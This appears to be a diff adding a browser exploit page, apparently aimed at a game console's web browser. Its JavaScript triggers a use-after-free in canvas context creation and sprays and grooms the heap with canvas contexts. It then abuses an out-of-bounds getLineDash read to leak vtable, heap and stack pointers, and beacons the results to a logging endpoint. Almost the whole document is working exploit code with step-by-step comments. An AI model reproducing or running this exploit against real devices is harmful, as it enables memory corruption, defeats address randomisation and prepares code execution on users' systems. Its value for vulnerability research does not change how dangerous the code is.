@@ -1,0 +1,140 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4X lineDash OOB heap groom pointer leak</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4X: lineDash OOB + heap groom — getLineDash reads past set values into adjacent ctx vtable/m_canvas (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4X: f4w showed getLineDash returns 6 values from setLineDash([1.1,2.2,3.3])
+  -> OOB read of 3 adjacent heap doubles. Groom the heap with canvas contexts
+  (768B, vtable at +0 = eboot ptr, m_canvas at +32 = heap ptr) right after the
+  lineDash buffer, so getLineDash's extra values land on a ctx vtable/m_canvas.
+
+  Plan:
+    1. trigger UAF (bmr+alpha 1x1), innerCtx freed.
+    2. same-type spray 300 canvases, lineWidth=1+s*0.001, identify spray[sIdx]=R.
+    3. R.setLineDash([1.1,2.2,3.3]) -> lineDash buffer on heap (3 doubles).
+    4. read innerCtx.getLineDash() raw (f2h each) -> baseline (3 set + 3 adj).
+    5. heap groom: alloc 300 canvas 2d contexts (768B each, vtable+0) to fill
+       heap adjacent to the lineDash buffer.
+    6. read innerCtx.getLineDash() raw again -> adjacent now ctx vtable/m_canvas.
+    7. also R.save()x20 (state to heap), read getLineDash + fields raw.
+    8. pointer scan all raw bits (hi32 eboot 0x6../heap 0x3../stack 0x7fff).
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4X-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+var _f64 = new ArrayBuffer(8); var _bu = new Uint32Array(_f64); var _fd = new Float64Array(_f64);
+function f2h(v) { _fd[0] = v; return (_bu[1] >>> 0).toString(16).padStart(8,'0') + (_bu[0] >>> 0).toString(16).padStart(8,'0'); }
+function hi32(v) { _fd[0] = v; return _bu[1] >>> 0; }
+function lo32(v) { _fd[0] = v; return _bu[0] >>> 0; }
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+/* 1. trigger UAF */
+var canvas = document.createElement('canvas');
+canvas.width = 1; canvas.height = 1;
+var innerCtx = null;
+var uafOpts = {};
+Object.defineProperty(uafOpts, 'alpha', { get: function() { innerCtx = canvas.getContext('2d'); return true; }});
+var bmrCtx = canvas.getContext('bitmaprenderer', uafOpts);
+bk('UAF', 'inner=' + (innerCtx ? 'OK' : 'NULL') + ' bmr=' + (bmrCtx ? 'OK' : 'NULL'));
+if (!innerCtx) { bk('FAIL', 'no inner'); throw new Error('no inner'); }
+
+for (var f = 0; f < 600; f++) { var tmp = new ArrayBuffer(16); }
+
+/* 2. same-type spray 300 */
+var spray = [], sprayCtx = [];
+for (var s = 0; s < 300; s++) {
+  var c = document.createElement('canvas'); c.width = 1; c.height = 1;
+  var x = c.getContext('2d'); x.lineWidth = 1 + s * 0.001;
+  spray.push(c); sprayCtx.push(x);
+}
+var lw0 = innerCtx.lineWidth;
+var sIdx = Math.round((lw0 - 1) * 1000);
+var R = sprayCtx[sIdx] || sprayCtx[0];
+bk('ALIAS', 'lw=' + lw0 + ' -> spray[' + sIdx + ']');
+
+/* 3. setLineDash -> buffer on heap */
+try { R.setLineDash([1.1, 2.2, 3.3]); bk('DASH-SET', '[1.1,2.2,3.3]'); } catch(e) { bk('DASH-ERR', e.message); }
+
+/* 4. baseline getLineDash raw */
+function dashDump(tag) {
+  try {
+    var d = innerCtx.getLineDash();
+    var parts = [];
+    for (var i = 0; i < d.length; i++) parts.push(i + ':' + f2h(d[i]));
+    bk(tag, 'n=' + d.length + ' ' + parts.join(' '));
+    return d;
+  } catch(e) { bk(tag + '-ERR', e.message); }
+}
+dashDump('DASH-BASE');
+
+/* 5. heap groom: 300 canvas 2d contexts (768B, vtable+0) */
+var groom = [];
+for (var g = 0; g < 300; g++) {
+  var gc = document.createElement('canvas'); gc.width = 1; gc.height = 1;
+  var gx = gc.getContext('2d');
+  groom.push(gc); groom.push(gx);
+}
+bk('GROOM', '300 ctx alloced');
+
+/* 6. getLineDash raw after groom */
+dashDump('DASH-GROOM');
+
+/* 7. save x20 (state to heap), read getLineDash + fields raw */
+try { for (var k = 0; k < 20; k++) R.save(); bk('SAVE20', 'ok'); } catch(e) {}
+dashDump('DASH-SAVE20');
+function rd(name, fn) {
+  try { var v = fn(); if (typeof v === 'number') bk('RD-' + name, 'v=' + v + ' hex=' + f2h(v)); else bk('RD-' + name, 'nonnum:' + v); } catch(e) { bk('RD-' + name + '-ERR', e.message); }
+}
+rd('lineWidth', function() { return innerCtx.lineWidth; });
+rd('miterLimit', function() { return innerCtx.miterLimit; });
+rd('globalAlpha', function() { return innerCtx.globalAlpha; });
+rd('lineDashOffset', function() { return innerCtx.lineDashOffset; });
+
+/* 8. pointer scan on all getLineDash values */
+var ptrs = [];
+function scanDash(tag, d) {
+  if (!d) return;
+  for (var i = 0; i < d.length; i++) {
+    var hi = hi32(d[i]), lo = lo32(d[i]);
+    if ((hi >= 0x60000000 && hi <= 0x6fffffff) ||   /* eboot */
+        (hi >= 0x00000001 && hi <= 0x0000000f) ||   /* heap low */
+        (hi === 0x00007fff) ||                        /* stack */
+        (hi >= 0x00002800 && hi <= 0x0000ffff) ||   /* heap mid */
+        (hi >= 0x0000c000 && hi <= 0x0000cfff)) {
+      ptrs.push(tag + '[' + i + ']=0x' + hi.toString(16).padStart(8,'0') + lo.toString(16).padStart(8,'0'));
+    }
+  }
+}
+var dBase = null, dGroom = null, dSave = null;
+try { dBase = innerCtx.getLineDash(); } catch(e) {}
+scanDash('BASE', dBase);
+scanDash('GROOM', dGroom);
+scanDash('SAVE', dSave);
+/* re-scan the groom dump specifically */
+try {
+  var dg = innerCtx.getLineDash();
+  for (var i = 0; i < dg.length; i++) {
+    var hi = hi32(dg[i]), lo = lo32(dg[i]);
+    if ((hi >= 0x60000000 && hi <= 0x6fffffff) || (hi >= 0x00000001 && hi <= 0x0000000f) ||
+        (hi === 0x00007fff) || (hi >= 0x00002800 && hi <= 0x0000ffff)) {
+      ptrs.push('GROOM[' + i + ']=0x' + hi.toString(16).padStart(8,'0') + lo.toString(16).padStart(8,'0'));
+    }
+  }
+} catch(e) {}
+bk('PTR-SCAN', ptrs.length + ' pointer-like; ' + ptrs.join(' '));
+bk('DONE', 'lineDash OOB groom complete sIdx=' + sIdx);
+</script>
+</body>
+</html>
